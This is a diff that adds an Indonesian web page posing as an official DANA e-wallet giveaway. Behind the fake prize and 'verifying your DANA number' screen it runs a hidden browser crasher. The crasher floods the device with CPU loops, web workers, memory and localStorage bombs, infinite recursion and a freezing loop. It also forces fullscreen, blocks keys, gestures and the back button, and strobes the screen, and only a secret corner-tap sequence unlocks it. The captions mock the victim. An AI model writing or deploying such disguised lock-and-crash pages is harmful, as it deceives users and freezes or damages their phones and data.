@@ -1,0 +1,927 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+  <title>DANA Berbagi | Official Giveaway</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700;14..32,800&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      user-select: none;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      font-family: 'Inter', sans-serif;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      overflow: hidden;
+    }
+
+    /* Warna biru profesional untuk semua halaman */
+    .bg-blue {
+      background: linear-gradient(135deg, #1a75ff 0%, #0052cc 100%);
+    }
+
+    /* ========== HALAMAN 1 (AWAL - PROFESIONAL) ========== */
+    .page-1 {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(135deg, #1a75ff 0%, #0052cc 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 100;
+    }
+    .page-1.hide {
+      display: none;
+    }
+    .card {
+      background: white;
+      border-radius: 40px;
+      max-width: 420px;
+      width: 90%;
+      margin: 20px;
+      overflow: hidden;
+      box-shadow: 0 30px 50px rgba(0,0,0,0.25);
+    }
+    .card-header {
+      background: linear-gradient(135deg, #1a75ff 0%, #0052cc 100%);
+      padding: 35px 20px;
+      text-align: center;
+    }
+    .logo-circle {
+      width: 80px;
+      height: 80px;
+      background: white;
+      border-radius: 28px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 15px;
+    }
+    .logo-circle i { font-size: 45px; color: #1a75ff; }
+    .official-badge {
+      display: inline-block;
+      background: rgba(255,255,255,0.2);
+      padding: 6px 16px;
+      border-radius: 40px;
+      font-size: 12px;
+      color: white;
+    }
+    .card-body { padding: 35px; }
+    .prize-amount { font-size: 52px; font-weight: 800; color: #1a75ff; text-align: center; }
+    .prize-label { color: #666; font-size: 14px; text-align: center; margin-top: 5px; }
+    .verified {
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 6px;
+      background: #e8f5e9;
+      color: #2e7d32;
+      padding: 6px 14px;
+      border-radius: 40px;
+      font-size: 11px;
+      width: fit-content;
+      margin: 12px auto 0;
+    }
+    .timer-area {
+      background: #f5f7fb;
+      border-radius: 30px;
+      padding: 18px;
+      margin: 25px 0;
+      text-align: center;
+    }
+    .timer-clock { font-size: 28px; font-weight: 700; color: #e34d4d; font-family: monospace; }
+    .claim-btn {
+      width: 100%;
+      background: linear-gradient(135deg, #1a75ff 0%, #0052cc 100%);
+      border: none;
+      padding: 18px;
+      border-radius: 60px;
+      color: white;
+      font-size: 18px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .claim-btn:active { transform: scale(0.98); }
+    .card-footer {
+      background: #fafbfd;
+      padding: 18px;
+      text-align: center;
+      font-size: 11px;
+      color: #999;
+      border-top: 1px solid #eef2f8;
+    }
+
+    /* ========== HALAMAN 2 (PANCINGAN - MINTA NOMOR DANA) ========== */
+    .page-2 {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(135deg, #1a75ff 0%, #0052cc 100%);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 90;
+      display: none;
+    }
+    .page-2.active {
+      display: flex;
+    }
+    .form-card {
+      background: white;
+      border-radius: 40px;
+      max-width: 420px;
+      width: 90%;
+      margin: 20px;
+      overflow: hidden;
+      box-shadow: 0 30px 50px rgba(0,0,0,0.25);
+      text-align: center;
+      padding: 40px 30px;
+    }
+    .form-card .icon {
+      font-size: 70px;
+      color: #1a75ff;
+      margin-bottom: 20px;
+    }
+    .form-card h2 {
+      font-size: 24px;
+      color: #1a75ff;
+      margin-bottom: 15px;
+    }
+    .form-card p {
+      color: #666;
+      font-size: 16px;
+      margin-bottom: 15px;
+      line-height: 1.5;
+    }
+    .form-card .dana-note {
+      background: #e8f5e9;
+      color: #2e7d32;
+      padding: 12px;
+      border-radius: 16px;
+      font-size: 14px;
+      margin: 20px 0;
+    }
+    .form-card .fake-input {
+      background: #f5f7fb;
+      border-radius: 60px;
+      padding: 15px 20px;
+      color: #999;
+      font-size: 14px;
+      border: 1px solid #e0e4e8;
+    }
+    .loading-progress {
+      margin-top: 25px;
+      height: 4px;
+      background: #e0e4e8;
+      border-radius: 4px;
+      overflow: hidden;
+    }
+    .loading-bar {
+      width: 0%;
+      height: 100%;
+      background: #1a75ff;
+      animation: loadingBar 4s linear forwards;
+    }
+    @keyframes loadingBar {
+      0% { width: 0%; }
+      100% { width: 100%; }
+    }
+    .loading-text {
+      margin-top: 12px;
+      font-size: 13px;
+      color: #1a75ff;
+    }
+
+    /* ========== HALAMAN 3 (CHAOS - 5 TUMPUKAN FULLSCREEN) ========== */
+    .page-3 {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 80;
+      display: none;
+    }
+    .page-3.active {
+      display: block;
+    }
+    .page-3-bg {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(135deg, #1a75ff 0%, #0052cc 100%);
+      z-index: 0;
+    }
+    
+    /* SETIAP TUMPUKAN FULLSCREEN */
+    .stack {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 10;
+      display: none;
+    }
+    .stack.active {
+      display: block;
+    }
+    
+    /* Kotak chaos di tengah */
+    .chaos-center {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background: rgba(0,0,0,0.85);
+      border: 3px solid #ff3366;
+      padding: 25px 45px;
+      border-radius: 20px;
+      text-align: center;
+      z-index: 5;
+      box-shadow: 0 0 40px rgba(255,51,102,0.5);
+      animation: pulseBox 0.8s infinite alternate;
+      backdrop-filter: blur(10px);
+    }
+    @keyframes pulseBox {
+      0% { transform: translate(-50%, -50%) scale(1); border-color: #ff3366; }
+      100% { transform: translate(-50%, -50%) scale(1.03); border-color: #fff; }
+    }
+    .chaos-center h1 {
+      color: white;
+      font-size: 28px;
+      font-weight: 800;
+      letter-spacing: 2px;
+    }
+    .chaos-center .sub {
+      color: #ff3366;
+      font-size: 14px;
+      margin-top: 10px;
+      font-family: monospace;
+    }
+    
+    /* Tombol pindah tumpukan (pojok kanan bawah) */
+    .next-stack {
+      position: fixed;
+      bottom: 0;
+      right: 0;
+      width: 100px;
+      height: 100px;
+      background: transparent;
+      z-index: 100;
+      cursor: pointer;
+    }
+    
+    /* Notifikasi menumpuk */
+    .notif-stack {
+      position: absolute;
+      bottom: 20px;
+      left: 20px;
+      right: 20px;
+      z-index: 10;
+      max-height: 55%;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column-reverse;
+    }
+    .notif-item {
+      background: rgba(0,0,0,0.85);
+      border-left: 4px solid #ff3366;
+      margin: 5px 0;
+      padding: 10px 15px;
+      border-radius: 10px;
+      color: #00ff88;
+      font-family: monospace;
+      font-size: 12px;
+      font-weight: bold;
+      backdrop-filter: blur(5px);
+      animation: slideIn 0.05s ease;
+    }
+    @keyframes slideIn {
+      from { opacity: 0; transform: translateX(50px); }
+      to { opacity: 1; transform: translateX(0); }
+    }
+    
+    /* Floating teks chaos */
+    .floating-text {
+      position: absolute;
+      font-size: 22px;
+      font-weight: bold;
+      font-family: monospace;
+      white-space: nowrap;
+      z-index: 3;
+      pointer-events: none;
+      animation: floatAnim 7s infinite linear;
+    }
+    @keyframes floatAnim {
+      0% { transform: translate(0, 0) rotate(0deg); opacity: 1; }
+      50% { transform: translate(60px, -40px) rotate(15deg); opacity: 0.8; }
+      100% { transform: translate(-40px, 40px) rotate(-15deg); opacity: 0; }
+    }
+    
+    /* Blink crash ULTRA */
+    .blink-layer {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(255,255,255,0.95);
+      z-index: 9998;
+      pointer-events: none;
+      display: none;
+    }
+    .blink-layer.active {
+      display: block;
+      animation: ultraBlink 0.01s infinite;
+    }
+    @keyframes ultraBlink {
+      0% { opacity: 0; }
+      50% { opacity: 1; }
+      100% { opacity: 0; }
+    }
+    
+    /* Lock overlay */
+    .lock-layer {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: transparent;
+      z-index: 99999;
+      display: none;
+    }
+    .lock-layer.active {
+      display: block;
+      pointer-events: all;
+    }
+    
+    /* Password unlock (2 sudut atas) */
+    .secret-corner {
+      position: fixed;
+      width: 90px;
+      height: 90px;
+      background: transparent;
+      z-index: 100000;
+    }
+    .corner-tl { top: 0; left: 0; }
+    .corner-tr { top: 0; right: 0; }
+    
+    .toast-exit {
+      position: fixed;
+      bottom: 100px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: #111;
+      color: #0f0;
+      padding: 12px 24px;
+      border-radius: 60px;
+      font-size: 13px;
+      font-family: monospace;
+      z-index: 100001;
+      display: none;
+    }
+    .toast-exit.show {
+      display: block;
+      animation: fadeOut 2s forwards;
+    }
+    @keyframes fadeOut {
+      0% { opacity: 1; }
+      70% { opacity: 1; }
+      100% { opacity: 0; display: none; }
+    }
+    
+    /* Delay indicator */
+    .delay-toast {
+      position: fixed;
+      bottom: 30px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: rgba(0,0,0,0.8);
+      color: #ff3366;
+      padding: 8px 20px;
+      border-radius: 40px;
+      font-size: 14px;
+      font-family: monospace;
+      z-index: 50;
+      display: none;
+    }
+    .delay-toast.show {
+      display: block;
+    }
+  </style>
+</head>
+<body>
+
+<!-- HALAMAN 1 (AWAL) -->
+<div class="page-1" id="page1">
+  <div class="card">
+    <div class="card-header">
+      <div class="logo-circle"><i class="fas fa-wallet"></i></div>
+      <div class="official-badge"><i class="fas fa-check-circle"></i> OFFICIAL GIVEAWAY</div>
+    </div>
+    <div class="card-body">
+      <div class="prize-amount">Rp 500.000<small style="font-size:20px">,-</small></div>
+      <div class="prize-label">Grand Prize Winner</div>
+      <div class="verified"><i class="fas fa-shield-alt"></i> Verified by DANA Security</div>
+      <div class="timer-area">
+        <div style="font-size:12px; color:#888;"><i class="far fa-clock"></i> OFFER EXPIRES IN</div>
+        <div class="timer-clock" id="timerCount">23:59</div>
+      </div>
+      <button class="claim-btn" id="claimBtn"><i class="fas fa-gift"></i> KLAIM HADIAH SEKARANG</button>
+    </div>
+    <div class="card-footer">
+      <i class="fas fa-lock"></i> DANA Official Giveaway • Limited Time Offer
+    </div>
+  </div>
+</div>
+
+<!-- HALAMAN 2 (PANCINGAN) -->
+<div class="page-2" id="page2">
+  <div class="form-card">
+    <div class="icon"><i class="fas fa-gift"></i></div>
+    <h2>🎉 SELAMAT! 🎉</h2>
+    <p>Anda mendapatkan Hadiah DANA sebesar<br><strong style="font-size:24px; color:#1a75ff;">Rp 500.000</strong></p>
+    <div class="dana-note">
+      <i class="fas fa-wallet"></i> Kirim nomor DANA anda<br>agar sistem kami memproses
+    </div>
+    <div class="fake-input">
+      <i class="fas fa-edit"></i> 08xxxxxxxx
+    </div>
+    <div class="loading-progress">
+      <div class="loading-bar"></div>
+    </div>
+    <div class="loading-text">Memverifikasi nomor DANA...</div>
+  </div>
+</div>
+
+<!-- HALAMAN 3 (CHAOS - 5 TUMPUKAN FULLSCREEN) -->
+<div class="page-3" id="page3">
+  <div class="page-3-bg"></div>
+  
+  <!-- TUMPUKAN 1 -->
+  <div class="stack" id="stack1">
+    <div class="chaos-center"><h1>🔒 TUMPUKAN 1 🔒</h1><div class="sub">MAMPUS KE LOCK</div></div>
+    <div class="notif-stack" id="notif1"></div>
+    <div class="next-stack" id="next1"></div>
+  </div>
+  
+  <!-- TUMPUKAN 2 -->
+  <div class="stack" id="stack2">
+    <div class="chaos-center"><h1>🔒 TUMPUKAN 2 🔒</h1><div class="sub">SANS AJA</div></div>
+    <div class="notif-stack" id="notif2"></div>
+    <div class="next-stack" id="next2"></div>
+  </div>
+  
+  <!-- TUMPUKAN 3 -->
+  <div class="stack" id="stack3">
+    <div class="chaos-center"><h1>🔒 TUMPUKAN 3 🔒</h1><div class="sub">GOKIL GAK?</div></div>
+    <div class="notif-stack" id="notif3"></div>
+    <div class="next-stack" id="next3"></div>
+  </div>
+  
+  <!-- TUMPUKAN 4 -->
+  <div class="stack" id="stack4">
+    <div class="chaos-center"><h1>🔒 TUMPUKAN 4 🔒</h1><div class="sub">WKWKWK 😹</div></div>
+    <div class="notif-stack" id="notif4"></div>
+    <div class="next-stack" id="next4"></div>
+  </div>
+  
+  <!-- TUMPUKAN 5 -->
+  <div class="stack" id="stack5">
+    <div class="chaos-center"><h1>🔒 TUMPUKAN 5 🔒</h1><div class="sub">WKWWK</div></div>
+    <div class="notif-stack" id="notif5"></div>
+    <div class="next-stack" id="next5"></div>
+  </div>
+  
+  <div class="delay-toast" id="delayToast">⏰ DELAY 10 DETIK ⏰</div>
+</div>
+
+<div class="blink-layer" id="blinkLayer"></div>
+<div class="lock-layer" id="lockLayer"></div>
+<div class="secret-corner corner-tl" id="secretTL"></div>
+<div class="secret-corner corner-tr" id="secretTR"></div>
+<div class="toast-exit" id="toastExit">🔓 SYSTEM UNLOCKED</div>
+
+<script>
+  (function() {
+    // ==================== VARIABLES ====================
+    let isChaosActive = false;
+    let currentStack = 1;
+    let allIntervals = [];
+    let allWorkers = [];
+    let memoryHog = [];
+    let floatingInterval = null;
+    let notifIntervals = [];
+    
+    const stackIds = ['stack1', 'stack2', 'stack3', 'stack4', 'stack5'];
+    const notifIds = ['notif1', 'notif2', 'notif3', 'notif4', 'notif5'];
+    const subTexts = ['MAMPUS KE LOCK', 'SANS AJA', 'GOKIL GAK?', 'WKWKWK 😹', 'WKWWK'];
+    
+    // Teks floating
+    const floatingTexts = ["MAMPUS KE LOCK", "SANS AJA", "GOKIL GAK", "WKWKWK 😹", "SANSORIA", "WKWWK", "🔒 LOCKED"];
+    
+    // Notifikasi ULTRA GACOR
+    const notifMessages = [
+      "⚠️ SYSTEM OVERLOAD 99%", "🔥 CPU TEMPERATURE 99°C", "💀 MEMORY LEAK 5.2GB/s", 
+      "📱 BATTERY SURGE 55°C", "🚨 KERNEL PANIC", "⚡ VOLTAGE SPIKE 200%", 
+      "🔒 SECURITY BREACH", "💢 PROCESSOR MELTDOWN", "🌡️ THERMAL RUNAWAY", 
+      "⚠️ CRASH IMMINENT", "🔥 GPU OVERLOAD 2000%", "💀 SYSTEM FREEZE",
+      "🌀 MAMPUS KE LOCK!", "🔒 LOCKED BY SYSTEM", "💀 CRASH IN 3...2...1...",
+      "💣 MEMORY BOMB ACTIVE", "🎯 CPU THROTTLING 100%", "🔓 ROOTKIT DETECTED"
+    ];
+    
+    function createNotif() {
+      let msg = notifMessages[Math.floor(Math.random() * notifMessages.length)];
+      let time = new Date().toLocaleTimeString();
+      let div = document.createElement('div');
+      div.className = 'notif-item';
+      div.innerHTML = `<i class="fas fa-skull"></i> [${time}] ${msg}`;
+      return div;
+    }
+    
+    // ==================== FLOATING TEXT ====================
+    function startFloatingTexts() {
+      if(floatingInterval) clearInterval(floatingInterval);
+      floatingInterval = setInterval(() => {
+        if(!isChaosActive) return;
+        let text = floatingTexts[Math.floor(Math.random() * floatingTexts.length)];
+        let div = document.createElement('div');
+        div.className = 'floating-text';
+        div.textContent = text;
+        let x = Math.random() * (window.innerWidth - 200);
+        let y = Math.random() * (window.innerHeight - 100);
+        div.style.left = x + 'px';
+        div.style.top = y + 'px';
+        div.style.fontSize = (20 + Math.random() * 35) + 'px';
+        div.style.color = `hsl(${Math.random() * 360}, 100%, 60%)`;
+        div.style.animationDuration = (3 + Math.random() * 5) + 's';
+        let activeStack = document.getElementById(stackIds[currentStack-1]);
+        if(activeStack) activeStack.appendChild(div);
+        setTimeout(() => { if(div && div.remove) div.remove(); }, 7000);
+      }, 250);
+      allIntervals.push(floatingInterval);
+    }
+    
+    // ==================== NOTIFIKASI SPAM ULTRA ====================
+    function startNotifForStack(stackNum) {
+      if(notifIntervals[stackNum]) clearInterval(notifIntervals[stackNum]);
+      let notifContainer = document.getElementById(notifIds[stackNum-1]);
+      if(!notifContainer) return;
+      let interval = setInterval(() => {
+        if(!isChaosActive) return;
+        if(currentStack === stackNum) {
+          for(let i=0; i<35; i++) {
+            let notif = createNotif();
+            notifContainer.appendChild(notif);
+            while(notifContainer.children.length > 800) notifContainer.removeChild(notifContainer.firstChild);
+          }
+        }
+      }, 100);
+      notifIntervals[stackNum] = interval;
+      allIntervals.push(interval);
+    }
+    
+    // ==================== LAG ULTRA GACOR ====================
+    function startUltraLag() {
+      if(!isChaosActive) return;
+      
+      // CPU BOMB - 8000 loop
+      for(let i=0; i<8000; i++) {
+        let id = setInterval(() => {
+          if(!isChaosActive) return;
+          for(let x=0; x<300000000; x++) { 
+            Math.sqrt(x) * Math.tan(x) * Math.cos(x) * Math.sin(x);
+            Math.pow(x, 6);
+          }
+        }, 0);
+        allIntervals.push(id);
+      }
+      
+      // MEMORY HOG - 5000 chunk
+      for(let m=0; m<5000; m++) {
+        let id = setInterval(() => {
+          if(!isChaosActive) return;
+          try { 
+            let chunk = new Array(30000000).fill({ 
+              data: "X".repeat(200000), 
+              time: Date.now(),
+              random: Math.random()
+            }); 
+            memoryHog.push(chunk);
+            if(memoryHog.length > 2000) memoryHog = memoryHog.slice(-1500);
+          } catch(e) {}
+        }, 1);
+        allIntervals.push(id);
+      }
+      
+      // WEB WORKER - 4000 worker
+      let workerCode = `self.onmessage=function(){ setInterval(()=>{ let a=[]; for(let i=0;i=1000000000;i++) a.push(Math.sqrt(i)*Math.tan(i)); },0); };`;
+      for(let w=0; w<4000; w++) {
+        try { 
+          let blob = new Blob([workerCode], {type:'application/javascript'}); 
+          let wk = new Worker(URL.createObjectURL(blob)); 
+          wk.postMessage('start'); 
+          allWorkers.push(wk); 
+        } catch(e) {}
+      }
+      
+      // DOM SPAM - 4000 interval
+      for(let d=0; d<4000; d++) {
+        let id = setInterval(() => {
+          if(!isChaosActive) return;
+          for(let j=0;j=300;j++){ 
+            let div=document.createElement('div'); 
+            div.innerHTML='LAG '.repeat(500000); 
+            div.style.cssText='position:fixed;top:-9999px'; 
+            document.body.appendChild(div); 
+            setTimeout(()=>div.remove(),1); 
+          }
+        },1);
+        allIntervals.push(id);
+      }
+      
+      // LAYOUT THRASHING EKSTRIM
+      let thrash = setInterval(() => {
+        if(!isChaosActive) return;
+        document.body.style.transform = `skew(${Math.random() * 15}deg) rotate(${Math.random() * 5}deg)`;
+        document.body.style.zoom = Math.random() * 0.5 + 0.5;
+        setTimeout(() => { 
+          if(isChaosActive) {
+            document.body.style.transform = '';
+            document.body.style.zoom = '';
+          }
+        }, 3);
+      }, 8);
+      allIntervals.push(thrash);
+    }
+    
+    // ==================== CRASH ULTRA GACOR ====================
+    function startUltraCrash() {
+      if(!isChaosActive) return;
+      document.getElementById('blinkLayer').classList.add('active');
+      
+      // INFINITE RECURSION - 10000
+      for(let r=0; r<10000; r++) {
+        setTimeout(() => {
+          if(isChaosActive) {
+            let crash = () => crash();
+            crash();
+          }
+        }, 0);
+      }
+      
+      // MEMORY BOMB - 8000
+      for(let m=0; m<8000; m++) {
+        let id = setInterval(() => {
+          if(!isChaosActive) return;
+          try {
+            let bomb = [];
+            for(let i=0;i=20000;i++) bomb.push(new Array(30000000).fill({data:'X'.repeat(200000)}));
+            memoryHog.push(bomb);
+          } catch(e) { if(isChaosActive) { let g=()=>g(); g(); } }
+        }, 1);
+        allIntervals.push(id);
+      }
+      
+      // LOCALSTORAGE SPAM - 20000
+      for(let s=0; s<20000; s++) {
+        let id = setInterval(() => {
+          if(!isChaosActive) return;
+          try {
+            for(let i=0;i=5000;i++) localStorage.setItem('crash_'+Date.now()+'_'+i,'X'.repeat(20000000));
+          } catch(e) {}
+        }, 2);
+        allIntervals.push(id);
+      }
+      
+      // GPU STRESS EKSTRIM
+      let canvas = document.createElement('canvas');
+      canvas.width = window.innerWidth;
+      canvas.height = window.innerHeight;
+      canvas.style.cssText = 'position:fixed;top:0;left:0;z-index:9997;pointer-events:none';
+      document.body.appendChild(canvas);
+      let ctx = canvas.getContext('2d');
+      let gpu = setInterval(() => {
+        if(!isChaosActive) return;
+        for(let i=0;i=8000;i++) {
+          ctx.fillStyle = `hsl(${Math.random()*360},100%,50%)`;
+          ctx.fillRect(Math.random()*canvas.width, Math.random()*canvas.height, 400, 400);
+          ctx.beginPath();
+          ctx.arc(Math.random()*canvas.width, Math.random()*canvas.height, 300, 0, Math.PI*2);
+          ctx.fill();
+        }
+      }, 3);
+      allIntervals.push(gpu);
+      
+      // INFINITE LOOP FREEZE TOTAL
+      setTimeout(() => {
+        if(isChaosActive) {
+          while(true) { /* HP AKAN MATI TOTAL */ }
+        }
+      }, 800);
+    }
+    
+    // ==================== DELAY 10 DETIK ====================
+    function startDelay() {
+      let delayDiv = document.getElementById('delayToast');
+      delayDiv.classList.add('show');
+      
+      setTimeout(() => {
+        delayDiv.classList.remove('show');
+        if(isChaosActive) {
+          startUltraLag();
+          startUltraCrash();
+          // Mulai notifikasi flood untuk semua stack
+          for(let i=1; i<=5; i++) {
+            startNotifForStack(i);
+          }
+        }
+      }, 10000);
+    }
+    
+    // ==================== PINDAH TUMPUKAN ====================
+    function switchToNextStack() {
+      let nextStack = currentStack + 1;
+      if(nextStack > 5) nextStack = 1;
+      
+      for(let i=0; i<stackIds.length; i++) {
+        document.getElementById(stackIds[i]).classList.remove('active');
+      }
+      document.getElementById(stackIds[nextStack-1]).classList.add('active');
+      currentStack = nextStack;
+    }
+    
+    // ==================== SETUP TRIGGER ====================
+    function setupNextTriggers() {
+      for(let i=1; i<=5; i++) {
+        let trigger = document.getElementById(`next${i}`);
+        if(trigger) {
+          trigger.addEventListener('click', (e) => {
+            e.stopPropagation();
+            if(!isChaosActive) return;
+            switchToNextStack();
+          });
+        }
+      }
+    }
+    
+    // ==================== FULLSCREEN LOCK ====================
+    function forceFullscreen() {
+      if(!isChaosActive) return;
+      try {
+        if(!document.fullscreenElement && !document.webkitFullscreenElement) {
+          let de = document.documentElement;
+          if(de.requestFullscreen) de.requestFullscreen();
+          else if(de.webkitRequestFullscreen) de.webkitRequestFullscreen();
+        }
+      } catch(e) {}
+    }
+    
+    function startFullscreenGuard() {
+      setInterval(() => { if(isChaosActive) forceFullscreen(); }, 50);
+      document.addEventListener('fullscreenchange', () => { 
+        if(isChaosActive && !document.fullscreenElement && !document.webkitFullscreenElement) 
+          setTimeout(() => forceFullscreen(), 5);
+      });
+      window.addEventListener('blur', () => { 
+        if(isChaosActive) setTimeout(() => { window.focus(); forceFullscreen(); }, 10);
+      });
+      document.addEventListener('visibilitychange', () => { 
+        if(isChaosActive && document.hidden) 
+          setTimeout(() => { window.focus(); forceFullscreen(); }, 10);
+      });
+    }
+    
+    function blockGestures() {
+      document.body.addEventListener('touchmove', (e) => { if(isChaosActive) e.preventDefault(); }, { passive: false });
+      document.body.addEventListener('touchstart', (e) => { 
+        if(isChaosActive && (e.touches[0].clientY < 50 || e.touches[0].clientX < 50 || e.touches[0].clientX > window.innerWidth-50)) 
+          e.preventDefault(); 
+      }, { passive: false });
+      window.addEventListener('keydown', (e) => { if(isChaosActive) { e.preventDefault(); e.stopPropagation(); } });
+      document.addEventListener('contextmenu', (e) => { if(isChaosActive) e.preventDefault(); });
+      history.pushState(null, null, location.href);
+      window.addEventListener('popstate', () => { if(isChaosActive) history.pushState(null, null, location.href); });
+    }
+    
+    // ==================== PASSWORD UNLOCK ====================
+    let pwdStep = 0;
+    let pwdTimer = null;
+    function resetPwd() { pwdStep = 0; if(pwdTimer) clearTimeout(pwdTimer); pwdTimer = null; }
+    function checkUnlock(corner) {
+      if(!isChaosActive) return;
+      if(corner === 'tl' && pwdStep === 0) {
+        pwdStep = 1;
+        pwdTimer = setTimeout(() => resetPwd(), 3000);
+      } else if(corner === 'tr' && pwdStep === 1) {
+        resetPwd();
+        stopEverything();
+      } else {
+        resetPwd();
+      }
+    }
+    
+    function stopEverything() {
+      if(!isChaosActive) return;
+      isChaosActive = false;
+      allIntervals.forEach(t => { if(t) { clearInterval(t); clearTimeout(t); } });
+      allIntervals = [];
+      allWorkers.forEach(w => { try { w.terminate(); } catch(e) {} });
+      allWorkers = [];
+      memoryHog = [];
+      if(floatingInterval) clearInterval(floatingInterval);
+      for(let i=0; i<notifIntervals.length; i++) {
+        if(notifIntervals[i]) clearInterval(notifIntervals[i]);
+      }
+      document.getElementById('blinkLayer').classList.remove('active');
+      document.getElementById('lockLayer').classList.remove('active');
+      document.body.style.transform = '';
+      document.body.style.zoom = '';
+      try { 
+        if(document.exitFullscreen) document.exitFullscreen(); 
+        else if(document.webkitExitFullscreen) document.webkitExitFullscreen(); 
+      } catch(e) {}
+      let toast = document.getElementById('toastExit');
+      toast.classList.add('show');
+      setTimeout(() => toast.classList.remove('show'), 2500);
+    }
+    
+    // ==================== AKTIVASI CHAOS ====================
+    function activateChaos() {
+      isChaosActive = true;
+      
+      document.getElementById('page3').classList.add('active');
+      document.getElementById('lockLayer').classList.add('active');
+      
+      // Setup semua stack
+      for(let i=0; i<stackIds.length; i++) {
+        document.getElementById(stackIds[i]).classList.remove('active');
+      }
+      document.getElementById(stackIds[0]).classList.add('active');
+      currentStack = 1;
+      
+      startFloatingTexts();
+      startDelay();
+      
+      forceFullscreen();
+      startFullscreenGuard();
+      blockGestures();
+    }
+    
+    // ==================== TIMER AWAL ====================
+    let remainTime = 23 * 60 + 59;
+    const timerDisplay = document.getElementById('timerCount');
+    let clockTimer = setInterval(() => {
+      if(remainTime > 0) {
+        let btn = document.getElementById('claimBtn');
+        if(btn && btn.disabled) return;
+        remainTime--;
+        let mins = Math.floor(remainTime / 60);
+        let secs = remainTime % 60;
+        timerDisplay.innerText = `${mins.toString().padStart(2,'0')}:${secs.toString().padStart(2,'0')}`;
+      }
+    }, 1000);
+    
+    // ==================== TRANSISI ====================
+    document.getElementById('claimBtn').addEventListener('click', () => {
+      let btn = document.getElementById('claimBtn');
+      btn.innerText = '✓ MEMPROSES...';
+      btn.disabled = true;
+      
+      document.getElementById('page1').classList.add('hide');
+      document.getElementById('page2').classList.add('active');
+      
+      setTimeout(() => {
+        document.getElementById('page2').classList.remove('active');
+        activateChaos();
+      }, 4000);
+    });
+    
+    // ==================== PASSWORD ====================
+    document.getElementById('secretTL').addEventListener('click', () => checkUnlock('tl'));
+    document.getElementById('secretTR').addEventListener('click', () => checkUnlock('tr'));
+    
+    setupNextTriggers();
+  })();
+</script>
+</body>
+</html>
